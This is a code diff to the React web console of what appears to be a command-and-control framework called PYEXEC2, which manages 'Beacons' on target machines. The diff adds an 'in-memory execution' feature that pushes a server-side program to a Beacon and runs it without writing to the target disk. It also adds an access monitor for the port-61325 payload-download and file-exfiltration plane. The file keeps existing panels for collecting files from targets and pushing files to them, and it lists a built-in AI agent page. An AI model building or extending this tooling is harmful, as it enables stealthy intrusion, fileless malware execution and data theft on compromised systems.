+    <header className="page-head"><div><div className="eyebrow">ARTIFACT VAULT / 61325 TRANSFER PLANE</div><h1>文件管理<span>_</span></h1><p>管理从目标收集的文件、下发到目标的服务端文件，以及 61325 随机传输路径和来源 IP 白名单。</p></div><div className="quick-buttons"><label className="ghost file-upload-label">{busy ? '处理中…' : '上传文件到服务端'}<input type="file" onChange={e => { const file = e.target.files?.[0]; e.target.value = ''; uploadBrowser(file) }} disabled={busy} /></label><button className="ghost" onClick={cleanupRuntime} disabled={busy}>清理运行数据</button><button className="ghost danger" onClick={cleanupLogs} disabled={busy}>单独清理日志</button><button className="ghost" onClick={() => { load(); loadAccessLogs() }}>刷新</button></div></header>
     {msg && <Banner text={msg} />}
     <Panel title="服务端文件" eyebrow="SERVER ARTIFACTS" right={<span className="micro">{files.length} FILES · MAX 10 VISIBLE</span>}>
       <div className="file-table-scroll">
         <div className="table file-table">
           <div className="tr th"><span>文件名</span><span>来源</span><span>大小</span><span>状态</span><span>操作</span></div>
-          {files.map(file => <div className="tr" key={file.artifact_id}><span><strong className="mono file-storage-path" title={`/${file.storage_folder || '—'}/${file.storage_filename || file.name}`}>/{file.storage_folder || '—'}/{file.storage_filename || file.name}</strong></span><span className="mono">{file.beacon_id || file.source || 'browser'}<br />{file.source_ip || '—'}</span><span className="mono">{fmtBytes(file.size)}</span><span><Status status={file.status === 'ready' ? 'succeeded' : 'waiting'} /></span><span className="quick-buttons"><button className="link" onClick={() => downloadBrowser(file)}>下载到浏览器</button><button className="link" onClick={() => openPush(file)}>下发到 Beacon</button><button className="link danger" onClick={() => deleteFile(file)}>删除</button></span></div>)}
+          {files.map(file => <div className="tr" key={file.artifact_id}><span><strong className="mono file-storage-path" title={`/${file.storage_folder || '—'}/${file.storage_filename || file.name}`}>/{file.storage_folder || '—'}/{file.storage_filename || file.name}</strong></span><span className="mono">{file.beacon_id || file.source || 'browser'}<br />{file.source_ip || '—'}</span><span className="mono">{fmtBytes(file.size)}</span><span><Status status={file.status === 'ready' ? 'succeeded' : 'waiting'} /></span><span className="quick-buttons"><button className="link" onClick={() => downloadBrowser(file)}>下载到浏览器</button><button className="link" onClick={() => openMemexec(file)}>内存执行</button><button className="link" onClick={() => openPush(file)}>下发到 Beacon</button><button className="link danger" onClick={() => deleteFile(file)}>删除</button></span></div>)}
           {!files.length && <div className="empty">文件管理中还没有文件。可以在目标终端执行 download &lt;路径&gt;，或从本页上传。</div>}
         </div>
       </div>
@@ -3118,8 +5280,62 @@ function FileManagerPage({ beacons }) {
         {dataPlane.error && <div className="banner error">{dataPlane.error}</div>}
       </div>
     </Panel>
+    <div className="file-section-gap" />
+    <Panel title="访问日志" eyebrow="61325 ACCESS MONITOR" className="access-log-panel" right={<div className="quick-buttons access-log-actions"><span className="access-count-pill">{accessLogs.length} 条</span><button className="ghost" onClick={loadAccessLogs}>刷新日志</button><button className="ghost danger" onClick={clearAccessLogs} disabled={!accessLogs.length}>一键清除</button></div>}>
+      <div className="access-log-hero">
+        <div className="access-log-hero-copy"><strong>数据面访问监控</strong><span>记录 61325 的 /p 载荷下载、/u 上传、/d 文件下载以及任意 GET / POST / PUT 请求；未命中请求保持 401 / 0 字节。</span></div>
+        <div className="access-log-stats">
+          <div><span>总请求</span><strong>{accessStats.total}</strong></div>
+          <div className="ok"><span>命中</span><strong>{accessStats.hits}</strong></div>
+          <div className="bad"><span>401 / 未命中</span><strong>{accessStats.misses}</strong></div>
+          <div className="cyan"><span>载荷下载</span><strong>{accessStats.payloads}</strong></div>
+          <div className="violet"><span>文件传输</span><strong>{accessStats.transfers}</strong></div>
+        </div>
+      </div>
+      <div className="access-toolbar">
+        <input value={accessSearch} onChange={e => setAccessSearch(e.target.value)} placeholder="搜索 URL / IP / payload / artifact / reason / 请求体…" />
+        <div className="access-filter-group">
+          {[['all', '全部方法'], ['GET', 'GET'], ['POST', 'POST'], ['PUT', 'PUT'], ['OTHER', '其他']].map(([value, label]) => <button key={value} className={`access-filter-chip ${accessMethodFilter === value ? 'active' : ''}`} onClick={() => setAccessMethodFilter(value)}>{label}</button>)}
+        </div>
+        <div className="access-filter-group">
+          {[['all', '全部结果'], ['hit', '命中'], ['miss', '未命中'], ['payload', '载荷下载'], ['transfer', '文件传输']].map(([value, label]) => <button key={value} className={`access-filter-chip ${accessResultFilter === value ? 'active' : ''}`} onClick={() => setAccessResultFilter(value)}>{label}</button>)}
+        </div>
+        {accessFilterActive && <button className="ghost access-filter-reset" onClick={() => { setAccessSearch(''); setAccessMethodFilter('all'); setAccessResultFilter('all') }}>重置筛选</button>}
+      </div>
+      <div className="access-log-list">
+        {filteredAccessLogs.map((item, index) => {
+          const method = String(item.method || '').toUpperCase()
+          const hasBody = ['POST', 'PUT', 'PATCH'].includes(method)
+          const miss = accessIsMiss(item)
+          const target = item.payload_id
+            ? `payload=${item.payload_id}${item.payload_name ? ` · ${item.payload_name}` : ''}${item.beacon_id ? ` · beacon=${item.beacon_id}` : ''}`
+            : item.artifact_id
+              ? `artifact=${item.artifact_id}${item.filename ? ` · ${item.filename}` : ''}${item.folder ? ` · /${item.folder}/` : ''}`
+              : item.folder && item.filename ? `/${item.folder}/${item.filename}` : ''
+          return <article className={`access-log-card ${miss ? 'is-miss' : 'is-hit'}`} key={item.id || `${item.timestamp || ''}-${index}`}>
+            <span className="access-log-rail" />
+            <div className="access-log-content">
+              <div className="access-log-head">
+                <span className={`mono access-method method-${method.toLowerCase()}`}>{method || '—'}</span>
+                <span className={`access-code ${miss ? 'bad' : 'ok'}`}>{item.status ?? '—'}</span>
+                <span className={`access-kind-badge ${accessKindClass(item)}`}>{accessKindLabel(item)}</span>
+                <span className="mono access-log-ip">{item.client_ip || '—'}</span>
+                <span className="mono access-log-time">{String(item.timestamp || '').replace('T', ' ').slice(0, 19)}</span>
+                <span className="mono access-log-metrics">{Number(item.response_bytes || 0)} B · {Number(item.duration_ms || 0).toFixed(1)} ms</span>
+              </div>
+              <div className="access-log-url mono" title={item.url || item.path}>{item.url || item.path || '/'}</div>
+              {(target || item.reason) && <div className="access-log-chips">{target && <span className="access-chip target">{target}</span>}{item.reason && <span className="access-chip reason">{item.reason}</span>}</div>}
+              {hasBody && <div className="access-log-body"><div className="access-body-label">请求体{item.body_encoding === 'base64' ? ' · BASE64' : ''}</div><pre>{item.body_preview ? item.body_preview : '（空）'}{item.body_truncated ? ' …（已截断，仅显示前 4KB）' : ''}</pre></div>}
+              {(item.user_agent || item.referer) && <div className="access-log-meta mono">{item.user_agent ? `UA: ${item.user_agent}` : ''}{item.user_agent && item.referer ? ' · ' : ''}{item.referer ? `Referer: ${item.referer}` : ''}</div>}
+            </div>
+          </article>
+        })}
+        {!filteredAccessLogs.length && <div className="access-log-empty"><strong>{accessLogs.length ? '没有符合当前筛选条件的访问记录' : '还没有访问记录'}</strong><span>{accessLogs.length ? '调整搜索词或筛选条件后再试。' : '目标访问 61325 的 /p、/u、/d 或任意 GET / POST 路径后会显示在这里。'}</span></div>}
+      </div>
+    </Panel>
     {importOpen && <div className="modal-back"><div className="modal"><div className="modal-head"><div><div className="eyebrow">BATCH IMPORT</div><h2>批量导入 IP 白名单</h2><p className="micro">每行一个 CIDR / IP，也支持逗号分隔。</p></div><button className="ghost" onClick={() => setImportOpen(false)}>关闭</button></div><div className="form"><textarea className="import-ip-textarea" value={importText} onChange={e => setImportText(e.target.value)} placeholder="192.0.2.0/24&#10;10.0.0.5/32" autoFocus /><div className="modal-actions"><button className="ghost" onClick={() => setImportOpen(false)}>取消</button><button className="primary" onClick={importIps}>导入</button></div></div></div></div>}
     {ticketModal && <div className="modal-back"><div className="modal"><div className="modal-head"><div><div className="eyebrow">RANDOM TRANSFER TICKET</div><h2>{ticketModal.mode === 'edit' ? '编辑 Ticket' : '新增 Ticket'}</h2><p className="micro">每个 Ticket 独立设置来源 IP 白名单、有效期和最大大小。</p></div><button className="ghost" onClick={() => setTicketModal(null)}>关闭</button></div><div className="form"><label>传输方向<select value={ticketForm.direction} disabled={ticketModal.mode === 'edit'} onChange={e => setTicketForm({ ...ticketForm, direction: e.target.value })}><option value="upload">上传（目标 → 服务端）</option><option value="download">下载（服务端 → 目标 / 浏览器）</option></select></label>{ticketForm.direction === 'download' ? <div className="hint">下载 Ticket 不绑定文件。创建后把服务端文件中的 /随机文件夹/原文件名.file 追加到下载 URL 后面即可形成完整 curl 下载命令。</div> : <div className="hint">上传 Ticket 只需要 URL：/u/&lt;ticket&gt;/。上传时服务端自动生成随机文件夹和原文件名 + .file。</div>}<div className="file-security-section"><div className="file-security-head"><div><strong>允许来源 IP 白名单</strong><small>这个 Ticket 独立校验，不会自动继承其他 Ticket 的修改</small></div></div><div className="ip-pill-list">{ticketForm.allowed_ips.length ? ticketForm.allowed_ips.map(value => <span className="ip-pill" key={value}><code>{value}</code><button onClick={() => removeTicketIp(value)}>×</button></span>) : <span className="empty">尚未添加允许 IP；未设置时 Ticket 无法通过 IP 校验。</span>}</div><div className="ip-add-row"><input value={ticketIpDraft} onChange={e => setTicketIpDraft(e.target.value)} onKeyDown={e => { if (e.key === 'Enter') { e.preventDefault(); addTicketIp() } }} placeholder="CIDR / IP" /><button className="primary" onClick={addTicketIp}>添加 IP</button><button className="ghost" onClick={() => setTicketImportOpen(prev => !prev)}>批量导入</button></div>{ticketImportOpen && <div className="ticket-import-box"><textarea className="import-ip-textarea" value={ticketImportText} onChange={e => setTicketImportText(e.target.value)} placeholder="每行一个 CIDR / IP，也支持逗号分隔&#10;192.0.2.0/24&#10;10.0.0.5/32" autoFocus /><button className="primary" onClick={importTicketIps}>导入到当前 Ticket</button></div>}</div><div className="ticket-limit-block"><label>最大文件大小(bytes)<input type="number" min="1" value={ticketForm.max_bytes} onChange={e => setTicketForm({ ...ticketForm, max_bytes: e.target.value })} /></label><div className="ticket-limit-row"><label>失效次数（一次上传/下载算一次）<input type="number" min="1" value={ticketForm.max_uses} disabled={ticketForm.unlimited_uses} onChange={e => setTicketForm({ ...ticketForm, max_uses: e.target.value })} /></label><label>有效期(秒)<input type="number" min="30" value={ticketForm.ttl_seconds} disabled={ticketForm.unlimited_ttl} onChange={e => setTicketForm({ ...ticketForm, ttl_seconds: e.target.value })} /></label><label className="checkbox-line"><input type="checkbox" checked={ticketForm.unlimited_uses} onChange={e => setTicketForm({ ...ticketForm, unlimited_uses: e.target.checked })} /> 无限次数</label><label className="checkbox-line"><input type="checkbox" checked={ticketForm.unlimited_ttl} onChange={e => setTicketForm({ ...ticketForm, unlimited_ttl: e.target.checked })} /> 无限有效期</label></div></div><div className="modal-actions"><button className="ghost" onClick={() => setTicketModal(null)}>取消</button><button className="primary" onClick={saveTicket} disabled={busy}>{ticketModal.mode === 'edit' ? '保存 Ticket' : '创建 Ticket'}</button></div></div></div></div>}
+    {memexecArtifact && <div className="modal-back"><div className="modal"><div className="modal-head"><div><div className="eyebrow">IN-MEMORY EXECUTION</div><h2>内存执行服务端程序</h2><p className="micro">{memexecArtifact.name} · 由 Beacon 下载到内存后直接执行，不写目标磁盘</p></div><button className="ghost" onClick={() => setMemexecArtifact(null)}>关闭</button></div><div className="form"><label>目标 Beacon<select value={memexecBeacon} onChange={e => setMemexecBeacon(e.target.value)}>{onlineBeacons.map(item => <option value={item.id} key={item.id}>{item.hostname} · {item.remote_ip || item.client_ip || '—'} · {item.protocol} · Beacon ID: {item.id}</option>)}</select></label>{memexecBeacon && <div className="hint">对应 Beacon ID：<code>{memexecBeacon}</code></div>}<label>执行超时(秒)<input type="number" min="1" max="3600" value={memexecTimeout} onChange={e => setMemexecTimeout(e.target.value)} /></label><label className="checkbox-line"><input type="checkbox" checked={memexecCompress} onChange={e => setMemexecCompress(e.target.checked)} /> 中间使用 zlib 压缩传输，载荷在内存中解压后执行</label>{!onlineBeacons.length && <div className="empty">当前没有在线 Beacon</div>}<div className="modal-actions"><button className="ghost" onClick={() => setMemexecArtifact(null)}>取消</button><button className="primary" onClick={memexecToBeacon} disabled={memexecBusy || !onlineBeacons.length}>{memexecBusy ? '下发中…' : '下发并内存执行'}</button></div></div></div></div>}
     {pushArtifact && <div className="modal-back"><div className="modal"><div className="modal-head"><div><div className="eyebrow">PUSH ARTIFACT</div><h2>下发到 Beacon</h2><p className="micro">{pushArtifact.name} · {fmtBytes(pushArtifact.size)}</p></div><button className="ghost" onClick={() => setPushArtifact(null)}>关闭</button></div><div className="form"><label>目标 Beacon<select value={pushBeacon} onChange={e => setPushBeacon(e.target.value)}>{onlineBeacons.map(item => <option value={item.id} key={item.id}>{item.hostname} · {item.remote_ip || item.client_ip || '—'} · {item.protocol} · Beacon ID: {item.id}</option>)}</select></label>{pushBeacon && <div className="hint">对应 Beacon ID：<code>{pushBeacon}</code></div>}<label>目标路径<input value={pushPath} onChange={e => setPushPath(e.target.value)} /></label>{!onlineBeacons.length && <div className="empty">当前没有在线 Beacon</div>}<div className="modal-actions"><button className="ghost" onClick={() => setPushArtifact(null)}>取消</button><button className="primary" onClick={pushToBeacon} disabled={busy || !onlineBeacons.length}>下发文件</button></div></div></div></div>}
   </div>{confirmModal}</>
 }
@@ -3249,7 +5465,7 @@ function AppInner() {
   else if (page === 'ai-agent') content = null
   else if (page === 'notebooks') content = <Notebooks />
   else content = <Overview status={status} beacons={beacons} groups={groups} globalAuto={globalAuto} tasks={tasks} listeners={listeners} approvals={approvals} openBeacon={openBeacon} refresh={refresh} />
-  const pageLabel = page === 'beacon' ? 'BEACON NODE' : page === 'deploy' ? 'DEPLOYMENT BAY' : page === 'files' ? 'FILE MANAGER' : page === 'plugins' ? 'PLUGIN FORGE' : page === 'approvals' ? 'APPROVAL GATE' : page === 'ai-guide' ? 'AI INTEGRATION MANUAL' : page === 'ai-agent' ? 'BUILT-IN AI AGENT' : page === 'notebooks' ? 'LOCAL NOTEBOOK' : 'BEACON OVERVIEW'
+  const pageLabel = page === 'beacon' ? 'BEACON NODE' : page === 'deploy' ? 'DEPLOYMENT BAY' : page === 'files' ? 'FILE MANAGER' : page === 'plugins' ? 'PLUGIN FORGE' : page === 'approvals' ? 'APPROVAL GATE' : page === 'ai-guide' ? 'AI INTEGRATION MANUAL' : page === 'ai-agent' ? 'BUILT-IN AI AGENT' : page === 'notebooks' ? 'LOCAL NOTEBOOK / DRAWING' : 'BEACON OVERVIEW'
   return <div className="app"><div className="ambient-grid" aria-hidden="true" /><div className="ambient-scan" aria-hidden="true" /><aside className="sidebar"><div className="brand"><div className="brand-mark"><span>P</span><i /></div><div className="brand-copy"><strong>PYEXEC2</strong><small>COMMAND MATRIX</small></div></div><div className="nav-label">OPERATIONS</div><nav>{NAV.map(([id, label, icon]) => <button key={id} className={page === id || (id === 'overview' && page === 'beacon') ? 'active' : ''} onClick={() => setPage(id)}><span>{icon}</span><em>{label}</em>{id === 'approvals' && pendingApprovalCount > 0 ? <b className="nav-badge" aria-label={`${pendingApprovalCount} 条待审批`}>{pendingApprovalCount > 99 ? '99+' : pendingApprovalCount}</b> : <i className="nav-pip" />}</button>)}</nav><div className="side-signal"><span /><span /><span /><span /><span /></div><div className="side-bottom"><div className="token-state"><span className="dot online" /> ENCRYPTED LINK</div><div className="side-role"><span>ROLE</span><strong>{session?.role || 'human'}</strong></div><div className="micro">server: {status?.workdir || '—'}</div><div className="micro">approval: {status?.approval_mode || '—'}</div></div></aside><main className="main"><header className="topbar"><div className="topbar-left"><span className="hex-dot" /><div><span className="eyebrow">SECURE CONTROL PLANE</span><strong>{pageLabel}</strong></div></div><div className="top-meta"><span className="meta-chip">{beacons.filter(b => b.status === 'online').length}/{beacons.length} <small>BEACONS</small></span><span className="meta-chip">{tasks.length} <small>TASKS</small></span><span className="meta-chip">{plugins.length} <small>PLUGINS</small></span><span className="clock">{clock}</span></div></header>{error && <Banner text={error} tone="error" />}<div className="content-shell"><div className={`persistent-page ${page === 'ai-agent' ? 'active' : ''}`}><AIAgent onOpenApprovals={() => setPage('approvals')} /></div>{page !== 'ai-agent' && content}</div><footer className="annunciator"><span className="ann-lamp" /><span>SYS // NOMINAL</span><span>UPLINK {beacons.filter(b => b.status === 'online').length}/{beacons.length}</span><span>ROLE {session?.role || 'human'}</span><span>MODE {status?.approval_mode === 'per_action' ? 'PER ACTION' : 'ALL ALLOW'}</span><span className="ann-right">PYEXEC2 // COMMAND MATRIX</span></footer></main>
       {beaconAlerts.length > 0 && <div className="beacon-toast-stack">
         {beaconAlerts.map(alert => <div className="beacon-online-toast" key={alert._alert_id} role="status" aria-live="polite">
